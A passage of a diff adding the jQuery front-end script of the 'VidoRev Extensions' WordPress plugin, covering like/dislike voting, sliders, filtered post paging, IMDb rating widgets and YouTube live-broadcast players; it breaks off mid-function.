@@ -1,0 +1,1267 @@
+/*
+Plugin Name: VidoRev Extensions
+Author: BeeTeam368
+Author URI: http://themeforest.net/user/beeteam368
+Version: 1.0.5
+License: Themeforest Licence
+License URI: http://themeforest.net/licenses
+*/
+
+var vidorev_builder_control = null;
+
+var imdb 	= {};
+imdb.rating = {};	
+imdb.rating.run = function(values){
+	if(typeof(values)==='object' && typeof(values.resource)==='object' && typeof(vidorev_builder_control)!=="undefined" && vidorev_builder_control!==null){	
+		vidorev_builder_control.imdb_rating_html(values.resource);		
+	}
+}
+
+;(function(factory) {
+    if(typeof define === 'function' && define.amd){
+        define(['jquery'], factory);
+    }else if (typeof exports !== 'undefined'){
+        module.exports = factory(require('jquery'));
+    }else{
+        factory(jQuery);
+    }
+}(function($){
+	'use strict';
+	
+	var prefix = 'vidorev_plugin';		
+	var vidorev_plugin = window.vidorev_plugin || {};
+	
+  	vidorev_plugin = (function(){
+		function vidorev_plugin(el, options){
+			var _ = this;
+			
+			_.defaults = {
+									
+			}
+			
+			if(typeof(options)==='object'){
+				_.options = $.extend({}, _.defaults, options);
+			}else{
+				_.options = _.defaults;
+			}
+			
+			_.global_youtube_API_ready = false;
+			
+			_.$el = $(el);
+			_.init();
+		}	
+			
+		return vidorev_plugin;
+	}());	
+		
+	/*init function [Core]*/
+	vidorev_plugin.prototype.init = function(){
+		var _ = this;
+		
+		_.like_action();
+		_.shortcode_slider_calc_width();
+		_.shortcode_slider();
+		_.filter_tab_responsive();
+		_.filter_action();
+		_.next_paged_action();
+		_.imdb_rating_jsonp();
+		_.youtubePreviewBroadcasts();
+		_.youtubeBroadcastsPrevNextRefresh();
+		_.youtubeBroadcastsTriggerFirstLoad();
+		_.vidorev_video_report();
+		
+		_.window_resize();
+		_.window_load();
+		
+		/*init*/		
+		_.$el.trigger(prefix+'init', [_]);/*init*/
+	}/*init function [Core]*/
+	
+	vidorev_plugin.prototype.like_action = function(){
+		var _ = this;
+		
+		_.$el.off('.vpLikeAction').on('click.vpLikeAction', '.like-action-control', function(){
+			var $t 				= $(this),
+				id 				= $.trim($t.attr('data-id')),
+				task_action 	= $.trim($t.attr('data-action')),
+				$likeaction		= _.$el.find('.like-action-control');
+				
+			if($t.find('.login-req').length>0){
+				return false;
+			}	
+			
+			var data 		= {
+				'action': 		'like_action_query',				
+				'post_id': 		id,
+				'task_action':	task_action,
+				'security':		vidorev_jav_js_object.security,					
+			}
+			
+			$likeaction.addClass('loading-ajax');
+			$t.addClass('add-load-icon');
+			
+			$.ajax({
+				type: 		'POST',
+				url: 		vidorev_jav_js_object.admin_ajax,
+				cache: 		false,
+				data: 		data,
+				dataType: 	'json',
+				success: 	function(data, textStatus, jqXHR){
+					if(typeof(data) === 'object'){
+						if(data.error == 0){
+							$likeaction.removeClass('active-item-sub');
+							if(data.has_voted==1){
+								$('.like-action-control[data-id="'+(id)+'"][data-action="like"]').addClass('active-item-sub');
+							}else if(data.has_voted==-1){
+								$('.like-action-control[data-id="'+(id)+'"][data-action="dislike"]').addClass('active-item-sub');
+							}
+							
+							$('.like-count[data-id="'+(id)+'"]').text(data.like_count);	
+							$('.dislike-count[data-id="'+(id)+'"]').text(data.dislike_count);
+							$('.like-count-full[data-id="'+(id)+'"]').text(data.like_count_full.toLocaleString());	
+							$('.dislike-count-full[data-id="'+(id)+'"]').text(data.dislike_count_full.toLocaleString());
+							
+							var likebar_percent = 0;
+							if(parseFloat(data.like_count_full) + parseFloat(data.dislike_count_full) == 0 || parseFloat(data.like_count_full) + parseFloat(data.dislike_count_full) < 0){
+								likebar_percent = 0;
+							}else{
+								likebar_percent = parseFloat(data.like_count_full) / (parseFloat(data.like_count_full) + parseFloat(data.dislike_count_full)) * 100;
+							}		
+							$('.like-dislike-bar-percent-control').css({'width':(likebar_percent)+'%'});						
+						}
+						
+						$likeaction.removeClass('loading-ajax');
+						$t.removeClass('add-load-icon');
+					}
+				},
+				error: function( jqXHR, textStatus, errorThrown ){
+				}
+			});
+		});		
+	}
+	
+	vidorev_plugin.prototype.window_load = function(){
+		var _ = this;
+		$(window).on('load', function(){
+			
+			/*action*/
+			/*action*/
+			
+		});
+	}
+	
+	vidorev_plugin.prototype.window_resize = function(){
+		var _ 				= this,
+			default_width 	= window.innerWidth;
+			
+		$(window).on('resize', function(){
+			if(default_width === window.innerWidth){
+				return;
+			}
+			
+			/*action*/
+			_.shortcode_slider_calc_width();
+			/*action*/
+			
+			default_width 	= window.innerWidth;
+		});
+	}
+	
+	vidorev_plugin.prototype.shortcode_slider_calc_width = function(){
+		var _ = this;
+		
+		var $fs = $('body.main-layout-boxed .page-slider-header.full-width-slider'),		
+			wW 	= window.innerWidth,
+			w	= $(window).width();
+		
+		if(wW >= 576 && wW < 768){
+			$fs.css({'margin-left':((540-w)/2)+'px', 'margin-right':((540-w)/2)+'px', 'max-width':(w)+'px'});
+		}else if(wW >= 768 && wW < 992){
+			$fs.css({'margin-left':((720-w)/2)+'px', 'margin-right':((720-w)/2)+'px', 'max-width':(w)+'px'});
+		}else if(wW >= 992 && wW < 1200){
+			$fs.css({'margin-left':((930-w)/2)+'px', 'margin-right':((930-w)/2)+'px', 'max-width':(w)+'px'});
+		}else if(wW>=1200){
+			$fs.css({'margin-left':((1140-w)/2)+'px', 'margin-right':((1140-w)/2)+'px', 'max-width':(w)+'px'});
+		}else{
+			$fs.css({'margin-left':'0', 'margin-right':'0', 'max-width':'none'});
+		}
+	}
+	
+	vidorev_plugin.prototype.shortcode_slider = function(){
+		var _ = this;
+		
+		_.$el.find('.is-shortcode-slider:not(.ready-setup)').each(function(index, element){
+			var $t 		= $(this),
+				p 		= $.parseJSON($t.attr('data-params')),
+				$sync 	= $('.'+(p['rnd_class'])).find('.sync-slider-small-control');
+			
+			$t.addClass('ready-setup');
+			
+			var options = {
+				arrows:false,
+				dots: false,
+				infinite: true,
+				speed: 500,
+				slidesToShow: 1,
+				adaptiveHeight: true,
+				focusOnSelect: false,
+				prevArrow: '<button class="slick-prev slick-arrow" aria-label="Previous" type="button"><i class="fa fa-angle-left" aria-hidden="true"></i></button>',
+				nextArrow: '<button class="slick-next slick-arrow" aria-label="Next" type="button"><i class="fa fa-angle-right" aria-hidden="true"></i></button>',
+			};
+			
+			if(p['fade']=='yes'){
+				options['fade'] = true;
+			}
+			
+			if(p['arrows']){
+				options['arrows'] = true;
+			}
+			
+			if(p['dots']){
+				options['dots'] = true;
+			}
+			
+			if(p['autoplay']!=0 && parseFloat(p['autoplay'])>0){
+				options['autoplay'] = true;
+				options['autoplaySpeed'] = p['autoplay'];
+			}
+			
+			switch(p['layout']){
+				case 'slider-1':
+					if($t.find('.slide-item').length<2){
+						return;
+					}					
+					break;
+				
+				case 'slider-2':
+					if($t.find('.slide-item').length<2){
+						return;
+					}	
+					break;
+					
+				case 'slider-3':
+					break;	
+					
+				case 'slider-4':
+					options['asNavFor'] = $sync;					
+					break;
+					
+				case 'slider-5':
+					options['slidesToShow'] 	= 3;
+					options['centerMode'] 		= true;
+					options['centerPadding'] 	= '15%';
+					options['responsive'] = [
+						{
+							breakpoint: 2181,
+							settings: {
+								slidesToShow: 	2,
+								centerPadding: '18%',
+							}
+						},
+						{
+							breakpoint: 1601,
+							settings: {
+								slidesToShow: 	2,
+								centerPadding: '15%',
+							}
+						},
+						{
+							breakpoint: 1025,
+							settings: {
+								slidesToShow: 	2,
+								centerPadding: '80px',
+							}
+						},
+						{
+							breakpoint: 992,
+							settings: {
+								slidesToShow: 	2,
+								centerPadding: '60px',
+							}
+						},
+						{
+							breakpoint: 768,
+							settings: {
+								slidesToShow: 	1,
+								centerPadding: '40px',
+							}
+						},
+						{
+							breakpoint: 481,
+							settings: {
+								slidesToShow: 	1,
+								centerPadding: '15px',
+							}
+						},
+					];
+					break;
+					
+				case 'slider-6':
+					options['slidesToShow'] 	= 4;
+					options['slidesToScroll'] 	= 4;
+					options['responsive'] = [
+						{
+							breakpoint: 1200,
+							settings: {
+								slidesToShow: 	3,
+								slidesToScroll:	3,								
+							}
+						},
+						{
+							breakpoint: 992,
+							settings: {
+								slidesToShow: 	2,
+								slidesToScroll: 2,								
+							}
+						},
+						{
+							breakpoint: 576,
+							settings: {
+								slidesToShow: 	1,
+								slidesToScroll: 1,								
+							}
+						},					
+					];
+					break;
+					
+				case 'slider-7':
+					break;
+					
+				case 'slider-8':
+					options['slidesToShow'] 	= 3;
+					options['responsive'] = [
+						{
+							breakpoint: 1200,
+							settings: {
+								slidesToShow: 	2,							
+							}
+						},						
+						{
+							breakpoint: 768,
+							settings: {
+								slidesToShow: 	1,
+								slidesToScroll: 1,								
+							}
+						},					
+					];
+					break;						
+			}
+			
+			$t.on('init', function(event, slick){
+				
+			});
+			
+			$t.find('img.ul-normal-effect').addClass('img-effect-setup img-loaded');
+			$t.slick(options);
+			
+			if($sync.length > 0){
+			
+				$sync.find('img.ul-normal-effect').addClass('img-effect-setup img-loaded');
+				$sync.slick({
+					slidesToShow: 4,
+					slidesToScroll: 1,
+					asNavFor: $t,
+					arrows:false,
+					dots: false,
+					focusOnSelect: true,
+					responsive:[
+						{
+							breakpoint: 1200,
+							settings: {
+								slidesToShow: 	3,
+								slidesToScroll:	1,								
+							}
+						},
+						{
+							breakpoint: 992,
+							settings: {
+								slidesToShow: 	2,
+								slidesToScroll: 1,								
+							}
+						},
+						{
+							breakpoint: 576,
+							settings: {
+								slidesToShow: 	1,
+								slidesToScroll: 1,
+								centerMode: true,								
+							}
+						},					
+					]
+				});
+				
+			}
+		});
+
+	}
+	
+	vidorev_plugin.prototype.filter_tab_responsive = function(){
+		var _ = this;
+		
+		$('.filter-container-control:not(.ready-setup)').each(function(index, element) {
+			var $t 			= $(this),
+				elm_index 	= 'priority-wrapper-index-'+index+'rnd'+(Math.floor((Math.random() * 999) + 1)),
+				title_width	= 0;
+
+			$t.addClass('ready-setup').attr('id', elm_index);
+			
+			var $elm_index	= $('#'+(elm_index)),
+				css			= '';
+				
+			$('<style id="css-'+elm_index+'" type="text/css"></style>').appendTo('head');
+			
+			title_width	= $elm_index.find('.block-title-control').outerWidth(true) + 60;
+			css = '#'+elm_index+' .filter-items-control{min-width:calc(100% - '+title_width+'px); min-width:-webkit-calc(100% - '+title_width+'px); min-width:-ms-calc(100% - '+title_width+'px); min-width:-moz-calc(100% - '+title_width+'px);}}';				
+			$('#css-'+elm_index).html(css);	
+			
+			var nav = priorityNav.init({
+				mainNavWrapper				: '#'+(elm_index)+' .filter-items-control',
+				mainNav						: '.filter-items-wrapper-control',
+				navDropdownLabel			: '<span class="responsive-button"></span><span class="responsive-line"></span>',
+				navDropdownBreakpointLabel	: '<span class="responsive-button"></span><span class="responsive-line"></span>',
+				navDropdownClassName		: 'nav__dropdown',
+				navDropdownToggleClassName	: 'nav__dropdown-toggle',	
+				breakPoint					: 0,				
+			});				
+
+		});
+	}
+	
+	vidorev_plugin.prototype.filter_action = function(){
+		var _ = this;
+		
+		_.$el.off('.filterActionControl').on('click.filterActionControl', '.filter-action-control', function(e){
+			var $t 			= $(this),
+				$parent		= $t.parents('.sc-blocks-container-control'),
+				idParams	= $.trim($parent.attr('data-id')),
+				$nextAction = $parent.find('.next-prev-action[data-action="next"]'),
+				$prevAction = $parent.find('.next-prev-action[data-action="prev"]'),
+				$pnControl	= $parent.find('.bl-page-prev-next-control');
+			
+			if(idParams!='' && typeof(vidorev_layouts_query_params)!=='undefined' && typeof(vidorev_layouts_query_params[idParams]!=='undefined')){	
+				var params = vidorev_layouts_query_params[idParams];	
+				
+					params['data_ajax'] = 'yes';
+					params['filter'] 	= $.trim($t.attr('data-id'));
+					params['tax'] 		= $.trim($t.attr('data-taxonomy'));
+					params['paged'] 	= 1;
+					
+				if(params['filter']=='' || params['tax']==''){
+					return false;
+				}
+				
+				$parent.addClass('container-loading').find('.filter-action-control').removeClass('active-item');
+				$t.addClass('active-item');
+				
+				if($('.nav__dropdown.show', $parent).length>0 || $('.nav__dropdown-toggle.is-open', $parent).length>0){
+					$('.nav__dropdown.show', $parent).removeClass('show');
+					$('.nav__dropdown-toggle.is-open', $parent).removeClass('is-open');
+				}
+				
+				if($('.blog-wrapper-control[data-item="'+(params['filter'])+'"]', $parent).length>0){
+					setTimeout(function(){
+						
+						$parent.find('.blog-wrapper-control').removeClass('active-item');
+						
+						$('.blog-wrapper-control[data-item="'+(params['filter'])+'"].current-paged', $parent).addClass('active-item');
+						
+						if($('.blog-wrapper-control[data-item="'+(params['filter'])+'"][data-end="yes"]', $parent).length>0 && $('.blog-wrapper-control[data-item="'+(params['filter'])+'"]', $parent).length==1){
+							
+							$pnControl.hide();
+							
+						}else{
+							
+							var $block_active_check = $('.blog-wrapper-control[data-item="'+(params['filter'])+'"].active-item.current-paged', $parent);
+							
+							if($block_active_check.attr('data-end') == 'yes'){
+								
+								$nextAction.addClass('disabled-query');
+								
+							}else{
+								
+								$nextAction.removeClass('disabled-query');
+								
+							}
+							
+							if($block_active_check.attr('data-paged') == '1'){
+								
+								$prevAction.addClass('disabled-query');
+								
+							}else{
+								
+								$prevAction.removeClass('disabled-query');
+								
+							}
+							
+							$pnControl.show();
+						}
+						
+						$parent.removeClass('container-loading');
+						
+					}, 500);
+															
+					return false;
+				}	
+				
+				var paramsRequest = {
+					'params':		params,				
+					'action':		'blockajaxaction',
+					'security':		vidorev_jav_js_object.security,	
+				};
+				
+				$.ajax({
+					url:		vidorev_jav_js_object.admin_ajax,						
+					type: 		'POST',
+					data:		paramsRequest,
+					dataType: 	'html',
+					cache:		false,
+					success: 	function(data){
+						
+						$parent.find('.blog-wrapper-control').removeClass('active-item');						
+						$parent.find('.block-filter-control').append(data);
+						
+						var dataEnd = $parent.find('.blog-wrapper-control[data-item="'+(params['filter'])+'"].current-paged').attr('data-end');	
+						
+						if(typeof(vidorev_builder_control)!=="undefined" && vidorev_builder_control!==null){	
+							vidorev_builder_control.imdb_rating_jsonp();		
+						}
+						
+						if(typeof(window.vidorev_visible_image_opacity) !== 'undefined'){
+							window.vidorev_visible_image_opacity();
+						}
+											
+						if(dataEnd=='yes' || data==''){
+							
+							$pnControl.hide();
+							
+						}else{
+							
+							$pnControl.show();
+							
+						}
+						
+						$parent.find('.next-prev-action[data-action="prev"]').addClass('disabled-query');	
+						$parent.find('.next-prev-action[data-action="next"]').removeClass('disabled-query');
+											
+						$parent.removeClass('container-loading');						
+						
+					},
+					error:		function(){
+						
+						$parent.removeClass('container-loading');
+						
+					},
+				});
+			}
+		});
+	}
+	
+	vidorev_plugin.prototype.next_paged_action = function(){
+		var _ = this;
+		
+		_.$el.off('.nextPagedAction').on('click.nextPagedAction', '.next-prev-action', function(e){
+			var $t 			= $(this),
+				$parent		= $t.parents('.sc-blocks-container-control'),
+				idParams	= $.trim($parent.attr('data-id')),
+				$nextAction = $parent.find('.next-prev-action[data-action="next"]'),
+				$prevAction = $parent.find('.next-prev-action[data-action="prev"]');
+			
+			if(idParams!='' && typeof(vidorev_layouts_query_params)!=='undefined' && typeof(vidorev_layouts_query_params[idParams]!=='undefined')){	
+				var params = vidorev_layouts_query_params[idParams];	
+				
+					params['data_ajax'] = 'yes';
+					params['filter'] 	= $.trim($parent.find('.filter-action-control.active-item').attr('data-id'));
+					params['tax'] 		= $.trim($parent.find('.filter-action-control.active-item').attr('data-taxonomy'));
+					
+				if(params['filter']=='' || params['tax']==''){
+					params['filter'] 	= '0';
+					params['tax']		= 'all';
+				}
+				
+				$parent.addClass('container-loading');
+				
+				if($('.nav__dropdown.show', $parent).length>0 || $('.nav__dropdown-toggle.is-open', $parent).length>0){
+					$('.nav__dropdown.show', $parent).removeClass('show');
+					$('.nav__dropdown-toggle.is-open', $parent).removeClass('is-open');
+				}
+				
+				var current_paged 	= 1;
+				var $current_paged 	= $parent.find('.blog-wrapper-control[data-item="'+(params['filter'])+'"].current-paged');
+				
+				if($current_paged.length>0){
+					current_paged = parseFloat($current_paged.attr('data-paged'));
+				}
+				
+				var f_paged = 1;
+				
+				if($.trim($t.attr('data-action'))=='next'){
+					f_paged = current_paged + 1;
+				}else{					
+					f_paged = current_paged - 1;
+				}
+				
+				var $f_paged 			= $('.blog-wrapper-control[data-item="'+(params['filter'])+'"][data-paged="'+(f_paged)+'"]', $parent);
+				var $paged_in_filter 	= $('.blog-wrapper-control[data-item="'+(params['filter'])+'"]', $parent);
+				
+				if($f_paged.length>0){
+					
+					setTimeout(function(){
+						$paged_in_filter.removeClass('current-paged');
+						$f_paged.addClass('active-item current-paged');
+						
+						if(f_paged==1){
+							$prevAction.addClass('disabled-query');
+						}else{
+							$prevAction.removeClass('disabled-query');
+						}
+						
+						if($f_paged.attr('data-end')=='yes'){
+							$nextAction.addClass('disabled-query');
+						}else{
+							$nextAction.removeClass('disabled-query');
+						}
+						
+						$parent.removeClass('container-loading');
+						
+					}, 500);	
+														
+					return false;
+				}
+				
+				params['paged'] = f_paged;
+				
+				var paramsRequest = {
+					'params':		params,				
+					'action':		'blockajaxaction',
+					'security':		vidorev_jav_js_object.security,	
+				};
+				
+				$.ajax({
+					url:		vidorev_jav_js_object.admin_ajax,						
+					type: 		'POST',
+					data:		paramsRequest,
+					dataType: 	'html',
+					cache:		false,
+					success: 	function(data){
+						
+						$paged_in_filter.removeClass('current-paged');						
+						$parent.find('.block-filter-control').append(data);
+						var dataEnd = $parent.find('.blog-wrapper-control[data-item="'+(params['filter'])+'"].active-item.current-paged').attr('data-end');
+						
+						if(typeof(vidorev_builder_control)!=="undefined" && vidorev_builder_control!==null){	
+							vidorev_builder_control.imdb_rating_jsonp();		
+						}
+						
+						if(typeof(window.vidorev_visible_image_opacity) !== 'undefined'){
+							window.vidorev_visible_image_opacity();
+						}
+						
+						if(dataEnd=='yes'){
+							$nextAction.addClass('disabled-query');
+						}
+						
+						$prevAction.removeClass('disabled-query');					
+						
+						$parent.removeClass('container-loading');						
+						
+					},
+					error:		function(){
+						
+						$parent.removeClass('container-loading');
+						
+					},
+				});
+			}
+		});
+	}
+	
+	vidorev_plugin.prototype.imdb_rating_jsonp = function(){
+		var _ = this;
+		$('.imdbRatingPlugin-control:not(.imdbRatingPlugin-ready)').each(function(index, element) {
+			
+			var $t = $(this);
+			
+			var dataTitle 	= $.trim($t.attr('data-title'));
+			var dataUser	= $.trim($t.attr('data-user'));
+			
+			if(typeof(dataTitle)!=='undefined' && typeof(dataUser)!=='undefined' && dataTitle!='' && dataUser!=''){
+				
+				$('.imdbRatingPlugin-control[data-title="'+(dataTitle)+'"]').addClass('imdbRatingPlugin-ready');
+				
+				$.ajax({
+					url:		'//p.media-imdb.com/static-content/documents/v1/title/' + dataTitle + '/ratings%3Fjsonp=imdb.rating.run:imdb.api.title.ratings/data.json?u=' + dataUser,						
+					type: 		'POST',
+					dataType: 	'jsonp',
+					cache:		false
+				});
+			}
+			
+		});
+	}
+	
+	vidorev_plugin.prototype.imdb_rating_html = function(resource){
+		var _ 				= this,
+			rating 			= typeof(resource.rating)==='number'?resource.rating:'NA',
+			imdb_logo_url 	= vidorev_jav_plugin_js_object.imdb_logo_url;
+		
+		var imdb_logo 		= '<img class="imdb-logo" src="'+(imdb_logo_url)+'.png" sizes="(max-width: 38px) 100vw, 38px" srcset="'+(imdb_logo_url)+'.png 38w, '+(imdb_logo_url)+'_retina_2x.png 54w, '+(imdb_logo_url)+'_retina_3x.png 101w">'
+		
+		var html 			= 	'<a href="//www.imdb.com'+(resource.id)+'" target="_blank">'
+									+(imdb_logo)+
+									'<span class="rating">'+
+										'<span class="rating-wrap">'+
+											'<span class="rt-point h5">'+(rating)+'</span>'+
+											'<span class="ofTen font-size-12">&nbsp;/&nbsp;10</span>'+
+										'</span>'+
+									'</span>'+
+									'<i class="fa fa-star star" aria-hidden="true"></i>'+
+								'</a>';
+				
+		$('.imdbRatingPlugin-control[data-title="'+(resource.id.split('/')[2])+'"]').html(html).addClass('imdbRatingStyle2');
+	}
+	
+	vidorev_plugin.prototype.setYoutubeAPIReady = function(vid_id){
+		
+		var _ = 			this,
+			prefix_vid_id = '';
+			
+		if(typeof(vid_id)!=='undefined'){
+			prefix_vid_id = vid_id;
+		}	
+		
+		setTimeout(function(){
+			if($('script[src*="youtube.com/iframe_api"]').length>0 || $('script[src*="www-widgetapi.js"]').length>0){			
+			
+				var triggerInterval = setInterval(function(){					
+					if(typeof(YT)!=='undefined' && typeof(YT.Player)!=='undefined'){
+						_.global_youtube_API_ready = true;
+						$(document).trigger(prefix+'youtubeAPIReadyPreview'+(prefix_vid_id), []);
+						clearInterval(triggerInterval);
+					}
+				},368);			
+				
+			}else{
+				
+				var you_API_YTdeferred = $.Deferred();	
+				
+				window.onYouTubeIframeAPIReady = function(){
+					you_API_YTdeferred.resolve(window.YT);
+				}
+						
+				var tag = document.createElement('script');
+				tag.src = "https://www.youtube.com/iframe_api";
+				var firstScriptTag = document.getElementsByTagName('script')[0];
+				firstScriptTag.parentNode.insertBefore(tag, firstScriptTag);
+			
+				you_API_YTdeferred.done(function(YT){
+					_.global_youtube_API_ready = true;
+					$(document).trigger(prefix+'youtubeAPIReadyPreview'+(prefix_vid_id), []);					
+				});
+			}
+		},368);	
+	}
+	
+	vidorev_plugin.prototype.youtubeBroadcastsPrevNextRefresh = function(){
+		var _ = this;
+		
+		_.$el.off('.broadcastsPageToken').on('click.broadcastsPageToken', '.next-prev-action', function(e){
+			var $t 			= $(this),
+				$broadcasts	= $t.parents('.youtube-broadcast-control'),
+				broadcastsID= $broadcasts.attr('id'),
+				action		= $t.attr('data-action'),
+				prevToken 	= $.trim($broadcasts.find('input.prev-page-token-control[type="hidden"]').val()),
+				nextToken	= $.trim($broadcasts.find('input.next-page-token-control[type="hidden"]').val()),
+				pageToken	= '',
+				$wrap_data	= $broadcasts.find('.blog-wrapper-control');
+				
+			if(action == 'prev'){
+				if(prevToken == ''){
+					return false;
+				}
+				
+				pageToken = prevToken;
+				
+			}else if(action == 'next'){
+				if(nextToken == ''){
+					return false;
+				}
+				
+				pageToken = nextToken;
+			}
+			
+			if(pageToken == ''){
+				return false;
+			}
+			
+			if(typeof(vidorev_jav_plugin_js_object)==='undefined'){
+				return false;
+			}
+			
+			if(typeof(vidorev_jav_plugin_js_object.youtube_broadcasts_params)==='undefined'){
+				return false;
+			}
+			
+			if(typeof(vidorev_jav_plugin_js_object.youtube_broadcasts_params[broadcastsID])==='undefined'){
+				return false;
+			}			
+			
+			var params = vidorev_jav_plugin_js_object.youtube_broadcasts_params[broadcastsID];
+			
+			if(typeof(params)!=='object'){
+				return false;
+			}
+			
+			$broadcasts.addClass('container-loading');
+			
+			params['pageToken'] = pageToken;
+			params['ajax'] = true;
+			
+			var newParamsRequest = {
+				'action':		'vidorev_request_pagetoken_youtube_broadcasts',
+				'params':		params,
+				'security':		vidorev_jav_js_object.security,	
+			}
+			
+			$.ajax({
+				url: 		vidorev_jav_js_object.admin_ajax,
+				type: 		'POST',
+				cache: 		false,
+				dataType: 	'html',
+				data:		newParamsRequest,
+				success: 	function(data){
+					
+					if($.trim(data)==''){
+						$broadcasts.find('.next-prev-action[data-action="prev"]').removeClass('disabled-query');
+						$broadcasts.find('.next-prev-action[data-action="next"]').addClass('disabled-query');
+						
+						$broadcasts.removeClass('container-loading cache-load-fist');
+						return false;
+					}
+					
+					$wrap_data.html(data);
+					
+					prevToken 	= $.trim($broadcasts.find('input.prev-page-token-control[type="hidden"]').val());
+					nextToken	= $.trim($broadcasts.find('input.next-page-token-control[type="hidden"]').val());
+					
+					if(typeof(prevToken)!=='undefined' && prevToken!=''){
+						$broadcasts.find('.next-prev-action[data-action="prev"]').removeClass('disabled-query');
+					}else{
+						$broadcasts.find('.next-prev-action[data-action="prev"]').addClass('disabled-query');
+					}	
+					
+					if(typeof(nextToken)!=='undefined' && nextToken!=''){
+						$broadcasts.find('.next-prev-action[data-action="next"]').removeClass('disabled-query');
+					}else{
+						$broadcasts.find('.next-prev-action[data-action="next"]').addClass('disabled-query');					
+					}
+					
+					var currentVideoPlayer = $broadcasts.find('.player-video-control').attr('data-current-player-id');
+					if(typeof(currentVideoPlayer)!=='undefined' && currentVideoPlayer!=''){
+						$broadcasts.find('.youtube-item-control[data-current-player-id="'+(currentVideoPlayer)+'"]').addClass('is-player-active');	
+					}
+					
+					$broadcasts.removeClass('container-loading cache-load-fist');									
+																														
+				},
+				error: 		function(err){
+					$broadcasts.removeClass('container-loading cache-load-fist');					
+				}
+			});
+		});
+		
+		_.$el.off('.broadcastsRefresh').on('click.broadcastsRefresh', '.refresh-broadcasts-control', function(e){
+			var $t 			= $(this),
+				$broadcasts	= $t.parents('.youtube-broadcast-control'),
+				broadcastsID= $broadcasts.attr('id'),
+				$wrap_data	= $broadcasts.find('.blog-wrapper-control');
+				
+			if(typeof(vidorev_jav_plugin_js_object)==='undefined'){
+				return false;
+			}
+			
+			if(typeof(vidorev_jav_plugin_js_object.youtube_broadcasts_params)==='undefined'){
+				return false;
+			}
+			
+			if(typeof(vidorev_jav_plugin_js_object.youtube_broadcasts_params[broadcastsID])==='undefined'){
+				return false;
+			}			
+			
+			var params = vidorev_jav_plugin_js_object.youtube_broadcasts_params[broadcastsID];
+			
+			if(typeof(params)!=='object'){
+				return false;
+			}
+			
+			$t.find('i.fa-refresh').addClass('fa-spin');
+			$broadcasts.addClass('container-loading');
+			
+			if(typeof(params['pageToken'])!=='undefined' && params['pageToken']!=''){
+				delete params['pageToken'];
+			}
+			params['ajax'] = true;
+			
+			var newParamsRequest = {
+				'action':		'vidorev_request_pagetoken_youtube_broadcasts',
+				'params':		params,
+				'security':		vidorev_jav_js_object.security,	
+			}
+			
+			$.ajax({
+				url: 		vidorev_jav_js_object.admin_ajax,
+				type: 		'POST',
+				cache: 		false,
+				dataType: 	'html',
+				data:		newParamsRequest,
+				success: 	function(data){
+					
+					$wrap_data.html(data);
+					
+					var prevToken 	= $.trim($broadcasts.find('input.prev-page-token-control[type="hidden"]').val());
+					var nextToken	= $.trim($broadcasts.find('input.next-page-token-control[type="hidden"]').val());
+					
+					if(typeof(prevToken)!=='undefined' && prevToken!=''){
+						$broadcasts.find('.next-prev-action[data-action="prev"]').removeClass('disabled-query');
+					}else{
+						$broadcasts.find('.next-prev-action[data-action="prev"]').addClass('disabled-query');
+					}	
+					
+					if(typeof(nextToken)!=='undefined' && nextToken!=''){
+						$broadcasts.find('.next-prev-action[data-action="next"]').removeClass('disabled-query');
+					}else{
+						$broadcasts.find('.next-prev-action[data-action="next"]').addClass('disabled-query');					
+					}
+					
+					var currentVideoPlayer = $broadcasts.find('.player-video-control').attr('data-current-player-id');
+					if(typeof(currentVideoPlayer)!=='undefined' && currentVideoPlayer!=''){
+						$broadcasts.find('.youtube-item-control[data-current-player-id="'+(currentVideoPlayer)+'"]').addClass('is-player-active');	
+					}		
+					
+					$broadcasts.removeClass('container-loading cache-load-fist');	
+					$t.find('i.fa-refresh').removeClass('fa-spin');								
+																														
+				},
+				error: 		function(err){
+					$broadcasts.removeClass('container-loading cache-load-fist');
+					$t.find('i.fa-refresh').removeClass('fa-spin');						
+				}
+			});	
+			
+		});
+	}
+	
+	vidorev_plugin.prototype.youtubeBroadcastsTriggerFirstLoad = function(broadCastID){
+		var _ = this;
+		
+		if(typeof(broadCastID)!=='undefined'){
+			
+			$('#'+(broadCastID)+' .refresh-broadcasts-control').trigger('click');
+			
+		}else{
+			
+			$('.cache-load-fist-control .refresh-broadcasts-control').trigger('click');
+			
+		}
+	}
+	
+	vidorev_plugin.prototype.youtubePreviewBroadcasts = function(){
+		var _ = this;
+		
+		_.$el.off('.broadcastsVideoAction').on('click.broadcastsVideoAction', '.open-live-video-control', function(e){
+			var $t 						= $(this),
+				$wrap 					= $t.parents('.youtube-item-control'),
+				youtube_video_id 		= $t.attr('data-video-id'),
+				$broadcasts				= $t.parents('.youtube-broadcast-control'),				
+				elem_id					= ($broadcasts.attr('id'))+'br-player-'+(youtube_video_id),
+				$playerControl			= $broadcasts.find('.player-video-control');
+			
+			$broadcasts.find('.youtube-item-control').removeClass('is-player-active');		
+					
+			$wrap.addClass('is-player-active').removeClass('is-mouseenter').find('.preview-video-control').removeClass('active-item').find('#'+(elem_id)).remove();
+			
+			$('html, body').stop().animate({scrollTop:($broadcasts.offset().top-$('#wpadminbar').height()-50)}, {duration:500}, function(){});
+			
+			$broadcasts.addClass('is-show-player');
+			
+			$playerControl.attr('data-current-player-id', youtube_video_id).find('iframe').remove();
+			$playerControl.attr('data-current-player-id', youtube_video_id).find('div[id]').remove();
+			
+			if($playerControl.attr('data-current-player-id') != youtube_video_id){				
+				return false;
+			}
+			
+			$playerControl.append('<div id="'+(elem_id)+'"><div>');
+			
+			var $player = null, 
+				options = {
+					enablejsapi:	1, 
+					html5:			1, 
+					wmode:			'transparent', 
+					modestbranding:	0, 
+					iv_load_policy:	3,
+					autoplay:		1,
+					playsinline:	1,
+					rel:			0,
+					showinfo:		0,
+					controls:		1,
+					mute:			0,
+				}
+			
+			var create_player = function(){
+				if($playerControl.attr('data-current-player-id') != youtube_video_id){
+					return false;
+				}
+				
+				$player = 	new YT.Player(
+					elem_id, 
+					{						
+						videoId: 		youtube_video_id,
+						playerVars: 	options,
+						events: {
+							'onReady': function(e){
+								e.target.unMute();
+								
+								if($playerControl.attr('data-current-player-id') != youtube_video_id){									
+									return false;
+								}
+								_.$el.on('vidorev_themeopenLightBoxVideoEventTrigger', function(){
+									try{
+										$player.pauseVideo();
+									}catch(error){
+										/*no player*/
+									}									
+								});
+							}
+						}
+					}									
+				);
+			}
+			
+			if(!_.global_youtube_API_ready){
+				$(document).on(prefix+'youtubeAPIReadyPreview'+(elem_id), function(){
+					create_player();
+				});				
+				_.setYoutubeAPIReady(elem_id);
+			}else{
+				create_player();
+			}	
+			
